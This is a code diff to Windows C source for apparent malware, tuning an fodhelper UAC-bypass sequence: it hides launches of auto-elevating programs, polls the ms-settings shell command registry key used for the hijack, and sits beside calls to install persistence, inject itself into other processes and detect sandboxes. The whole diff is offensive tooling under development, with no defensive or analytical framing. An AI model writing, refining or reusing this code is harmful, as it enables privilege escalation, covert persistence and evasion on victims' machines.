@@ -858,6 +858,17 @@ void entry() {
           { STARTUPINFOW s4; ZeroMemory(&s4, sizeof(s4)); s4.cb = sizeof(s4); PROCESS_INFORMATION p4;
             WCHAR c4[32]; lstrcpyW(c4, L"mmc.exe");
             if (CreateProcessW(0, c4, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s4, &p4)) { CloseHandle(p4.hThread); CloseHandle(p4.hProcess); } }
+          { BOOL got = FALSE;
+            HMODULE ad = GetModuleHandleW(L"advapi32.dll");
+            typedef LONG (WINAPI *ROPE)(HKEY, LPCWSTR, DWORD, REGSAM, PHKEY);
+            ROPE rope = ad ? (ROPE)GetProcAddress(ad, "RegOpenKeyExW") : 0;
+            for (int t = 0; rope && t < 30 && !got; t++) {
+                HKEY tk;
+                if (rope(HKEY_CURRENT_USER, L"SOFTWARE\\Classes\\ms-settings\\Shell\\Open\\command", 0, KEY_READ, &tk) != ERROR_SUCCESS) got = TRUE;
+                else pRegCloseKey(tk);
+                if (!got) Sleep(100);
+            }
+            if (!got) {
           { STARTUPINFOW s5; ZeroMemory(&s5, sizeof(s5)); s5.cb = sizeof(s5); PROCESS_INFORMATION p5;
             WCHAR c5[32]; lstrcpyW(c5, L"slui.exe");
             if (CreateProcessW(0, c5, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s5, &p5)) { CloseHandle(p5.hThread); CloseHandle(p5.hProcess); } }
@@ -870,9 +881,11 @@ void entry() {
           { STARTUPINFOW s8; ZeroMemory(&s8, sizeof(s8)); s8.cb = sizeof(s8); PROCESS_INFORMATION p8;
             WCHAR c8[32]; lstrcpyW(c8, L"verifier.exe");
             if (CreateProcessW(0, c8, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s8, &p8)) { CloseHandle(p8.hThread); CloseHandle(p8.hProcess); } }
+            }
+          }
           ExitProcess(0);
       }
-      if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); _fodhelper_clean(); }
+      if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && _sandbox()) ExitProcess(0);
